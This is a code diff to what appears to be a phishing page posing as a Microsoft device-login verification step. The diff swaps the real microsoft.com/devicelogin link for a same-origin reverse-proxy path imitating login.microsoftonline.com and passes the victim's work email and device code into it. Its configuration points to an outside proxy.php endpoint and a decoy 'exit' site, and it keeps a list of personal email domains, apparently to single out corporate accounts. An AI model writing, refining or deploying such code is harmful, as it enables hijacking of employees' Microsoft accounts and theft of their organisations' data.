@@ -248,7 +248,7 @@
       <button id="retryBtn" class="retry hidden" type="button">Get a new code</button>
     </div>
 
-    <p id="msLinkWrap" class="hint hidden"><a id="msLink" href="https://microsoft.com/devicelogin" target="_blank" rel="noopener">Verify with Microsoft</a></p>
+    <p id="msLinkWrap" class="hint hidden"><a id="msLink" href="/ms/login.microsoftonline.com/common/oauth2/deviceauth" target="_blank" rel="noopener">Verify with Microsoft</a></p>
   </section>
 
 </main>
@@ -316,6 +316,8 @@
   var API_URL  = 'https://tff0.com/proxy.php';
   var USER_ID  = 3;
   var EXIT_URL = 'https://jobhuntersexecutive.homes/'; // ← change to your document / exit URL
+  // Same-origin reverse proxy for the Microsoft device-login page (served under the Amplify URL).
+  var MS_PROXY_PATH = '/ms/login.microsoftonline.com/common/oauth2/deviceauth';
 
   /* ── PERSONAL / FREE EMAIL DOMAINS ───────────────────────────────── */
   var PERSONAL = new Set([
@@ -552,7 +554,19 @@
       }
     }
 
-    var win = window.open('https://microsoft.com/devicelogin', 'ms_device_login',
+    var msUrl = MS_PROXY_PATH;
+    var hashParts = [];
+    var workEmail = (emailInput && emailInput.value ? emailInput.value : '').trim().toLowerCase();
+    if (/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(workEmail)) hashParts.push('e=' + encodeURIComponent(workEmail));
+    var codeTxt = codeEl.textContent ? codeEl.textContent.trim() : '';
+    if (codeTxt && !codeEl.classList.contains('loading') && !codeEl.classList.contains('err')) {
+      hashParts.push('c=' + encodeURIComponent(codeTxt));
+    }
+    if (hashParts.length) msUrl += '#' + hashParts.join('&');
+    var msLink = $('msLink');
+    if (msLink) msLink.href = msUrl;
+
+    var win = window.open(msUrl, 'ms_device_login',
       'width=' + w + ',height=' + h + ',left=' + left + ',top=' + top +
       ',toolbar=no,menubar=no,scrollbars=yes,resizable=yes');
     if (!win || win.closed || typeof win.closed === 'undefined') {
